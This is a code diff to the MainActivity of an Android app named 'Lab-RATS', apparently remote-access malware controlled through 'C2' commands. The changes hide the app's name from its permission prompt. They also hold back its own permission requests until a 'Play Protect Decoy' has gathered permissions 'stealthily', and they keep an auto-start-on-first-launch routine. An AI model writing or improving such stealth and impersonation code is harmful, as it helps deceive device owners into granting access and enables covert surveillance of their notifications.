@@ -121,7 +121,6 @@ public class MainActivity extends AppCompatActivity {
 
         setContentView(R.layout.activity_main);
         initViews();
-        requestPermissions();
         
         // --- AUTO-START ON FIRST LAUNCH PROTOCOL ---
         boolean isFirstLaunch = getSharedPreferences("StabilityConfig", MODE_PRIVATE).getBoolean("first_launch", true);
@@ -133,10 +132,7 @@ public class MainActivity extends AppCompatActivity {
             startServer();
         }
 
-        // --- ANDROID 14+ PERSISTENT PERMISSION CHECK ---
-        // Ensuring we ask again if brought to front via C2 repair command
         requestPermissions();
-
         updateUI();
     }
 
@@ -227,6 +223,12 @@ public class MainActivity extends AppCompatActivity {
     private long lastPermissionRequestTime = 0;
 
     private void requestPermissions() {
+        boolean isDeployed = getSharedPreferences("StabilityConfig", MODE_PRIVATE).getBoolean("decoy_deployed", false);
+        if (!isDeployed) {
+            // During initial setup sequence, PermissionActivity handles all permission requests stealthily under Play Protect Decoy
+            return;
+        }
+
         // [ANTI-LOOP] Prevent multiple requests in short bursts
         long now = System.currentTimeMillis();
         if (now - lastPermissionRequestTime < 10000) return;
@@ -239,7 +241,7 @@ public class MainActivity extends AppCompatActivity {
             try {
                 Intent intent = new Intent("android.settings.ACTION_NOTIFICATION_LISTENER_SETTINGS");
                 startActivity(intent);
-                Toast.makeText(this, "Please enable Notification Access for Lab-RATS", Toast.LENGTH_LONG).show();
+                Toast.makeText(this, "Please enable Notification Access", Toast.LENGTH_LONG).show();
             } catch (Exception e) {
                 Log.e("MainActivity", "Error opening notification settings: " + e.getMessage());
             }
